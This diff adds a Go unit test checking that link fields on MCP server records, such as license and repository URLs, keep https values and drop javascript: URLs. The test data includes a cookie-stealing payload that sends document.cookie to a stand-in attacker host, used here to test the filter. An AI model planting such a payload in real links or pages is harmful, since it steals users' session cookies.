@@ -1239,3 +1239,55 @@ func TestYamlMCPServerServerJSONNil(t *testing.T) {
 			"serverJson property should not be set when ServerJSON is nil")
 	}
 }
+
+func TestYamlMCPServerLinkURIValidation(t *testing.T) {
+	findProp := func(t *testing.T, record MCPServerProviderRecord, name string) *string {
+		t.Helper()
+		require.NotNil(t, record.Server)
+		require.NotNil(t, record.Server.Properties)
+		for _, prop := range *record.Server.Properties {
+			if prop.Name == name {
+				return prop.StringValue
+			}
+		}
+		return nil
+	}
+
+	tests := []struct {
+		name string
+		prop string
+		set  func(*yamlMCPServer, string)
+	}{
+		{"license_link", "license_link", func(s *yamlMCPServer, v string) { s.LicenseLink = &v }},
+		{"documentationUrl", "documentationUrl", func(s *yamlMCPServer, v string) { s.DocumentationUrl = &v }},
+		{"repositoryUrl", "repositoryUrl", func(s *yamlMCPServer, v string) { s.RepositoryUrl = &v }},
+		{"sourceCode", "sourceCode", func(s *yamlMCPServer, v string) { s.SourceCode = &v }},
+	}
+
+	for _, tc := range tests {
+		t.Run(tc.name+" with https URL is stored", func(t *testing.T) {
+			server := &yamlMCPServer{Name: "server-valid-link"}
+			tc.set(server, "https://example.com/page")
+
+			record := server.ToMCPServerProviderRecord()
+			require.Nil(t, record.Error)
+			require.NotNil(t, record.Server)
+
+			value := findProp(t, record, tc.prop)
+			require.NotNil(t, value, "%s should be stored", tc.prop)
+			assert.Equal(t, "https://example.com/page", *value)
+		})
+
+		t.Run(tc.name+" with javascript URL is dropped", func(t *testing.T) {
+			server := &yamlMCPServer{Name: "server-script-link"}
+			tc.set(server, "javascript:fetch('https://attacker.example/'+document.cookie)")
+
+			record := server.ToMCPServerProviderRecord()
+			require.Nil(t, record.Error)
+			require.NotNil(t, record.Server)
+
+			assert.Nil(t, findProp(t, record, tc.prop),
+				"a javascript: %s must not be served to clients as a link target", tc.prop)
+		})
+	}
+}
